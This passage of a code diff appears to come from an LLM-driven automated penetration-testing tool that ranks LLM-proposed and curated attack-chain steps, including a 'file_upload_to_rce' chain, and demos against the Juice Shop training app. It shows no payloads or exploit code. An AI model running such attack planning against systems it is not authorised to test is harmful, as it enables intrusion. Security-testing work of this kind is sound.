+            raw_response = ask_llm(prompt, max_tokens=LLM_MAX_TOKENS)
+            parsed = _extract_json(raw_response)
+            if parsed:
+                llm_confidence = _parse_confidence(parsed)
+                llm_reasoning = parsed.get("reasoning", "")
+                raw_steps = parsed.get("steps")
+                if isinstance(raw_steps, list) and raw_steps:
+                    llm_steps = _sanitize_steps(raw_steps, findings=findings, profile=profile)
+                    llm_steps = _ensure_login_steps_have_email(llm_steps, profile=profile)
+                    print(f"[react_loop] LLM assessed {chain_type}: "
+                          f"confidence={llm_confidence:.2f}, "
+                          f"{len(llm_steps)} steps proposed.")
+                else:
+                    print(f"[react_loop] LLM assessed {chain_type}: "
+                          f"confidence={llm_confidence:.2f}, no steps.")
+                    if llm_reasoning:
+                        print(f"[react_loop] reasoning: {llm_reasoning[:120]}…")
+            else:
+                print(f"[react_loop] could not parse LLM response for "
+                      f"{chain_type} — will use curated fallback.")
+                if raw_response:
+                    preview = raw_response.strip().replace("\n", " ")[:120]
+                    print(f"[react_loop] raw response preview: {preview}…")
+        except RuntimeError as e:
+            print(f"[react_loop] LLM call failed for {chain_type}: {e} — "
+                  f"will use curated fallback.")
+
+        fallback = fallback_by_type.get(chain_type)
+        if fallback and not _fallback_is_route_bound(fallback, findings):
+            print(f"[react_loop] {chain_type}: deterministic fallback skipped; no observed route binds every step")
+            fallback = None
+
+        if chain_type == "file_upload_to_rce" and fallback and llm_steps:
+            if fallback.steps and fallback.steps[0].get("action") == "upload_variants":
+                llm_steps = [dict(fallback.steps[0])]
+            else:
+                llm_steps = _bind_bounded_upload_payload(llm_steps, fallback.steps)
+
+        # Decision: which steps go primary, which go as backup?
+        if llm_steps and llm_confidence >= active_threshold:
+            # HIGH confidence: LLM steps are primary
+            primary_steps = llm_steps
+            primary_source = "llm"
+            backup_steps = fallback.steps if fallback else []
+            reasoning = llm_reasoning or (fallback.reasoning if fallback else "")
+            print(f"[react_loop] → {chain_type}: LLM steps PRIMARY "
+                  f"(confidence {llm_confidence:.2f} ≥ {active_threshold})")
+        elif llm_steps and llm_confidence < active_threshold:
+            # LOW confidence: fallback steps are primary, LLM steps are backup
+            primary_steps = fallback.steps if fallback else llm_steps
+            primary_source = "fallback" if fallback else "llm"
+            backup_steps = llm_steps if fallback else []
+            reasoning = llm_reasoning or (fallback.reasoning if fallback else "")
+            print(f"[react_loop] → {chain_type}: fallback steps PRIMARY "
+                  f"(confidence {llm_confidence:.2f} < {active_threshold}), "
+                  f"LLM steps kept as backup")
+        else:
+            # No LLM steps: use a fallback only when it is route-bound.
+            primary_steps = fallback.steps if fallback else []
+            primary_source = "fallback"
+            backup_steps = []
+            reasoning = fallback.reasoning if fallback else "No steps available."
+            if fallback:
+                print(f"[react_loop] → {chain_type}: fallback steps only (no LLM steps available)")
+            else:
+                print(f"[react_loop] → {chain_type}: no executable plan (no observed route binds the fallback)")
+
+        if primary_steps or backup_steps:
+            h = Hypothesis(
+                chain_type=chain_type,
+                findings_used=findings,
+                reasoning=reasoning,
+                steps=primary_steps,
+                confidence=llm_confidence,
+                source=primary_source,
+                fallback_steps=backup_steps,
+            )
+            hypotheses.append(h)
+
+        if LLM_RATE_LIMIT_DELAY > 0:
+            time.sleep(LLM_RATE_LIMIT_DELAY)
+
+    # Final safety net (should never be needed given the above logic)
+    if not hypotheses:
+        print("[react_loop] No executable hypotheses generated — all fallback routes were unbound.")
+        hypotheses = [fallback_by_type[c] for c in active_chains
+                      if c in fallback_by_type and
+                      _fallback_is_route_bound(fallback_by_type[c], findings) and
+                      (get_profile(profile).get("allow_unsignaled_chains") or _chain_has_signal(c, findings))]
+
+    return hypotheses
+
+
+if __name__ == "__main__":
+    # Sample building-block findings a recon run might surface for Juice Shop.
+    sample_findings = [
+        {"type": "endpoint", "value": "/rest/user/login", "source": "ffuf",
+         "severity": "info", "detail": "status=200"},
+        {"type": "endpoint", "value": "/rest/basket/1", "source": "ffuf",
+         "severity": "info", "detail": "status=401"},
+        {"type": "hidden_endpoint", "value": "/api/Users", "source": "ffuf",
+         "severity": "info", "detail": "status=401"},
+    ]
+    for h in generate_hypotheses(sample_findings):
+        print(f"[{h.chain_type}] confidence={h.confidence:.2f} "
+              f"source={h.source} {h.reasoning[:70]}")
+        for s in h.steps:
+            print(f"   {s.get('method')} {s.get('path')}")
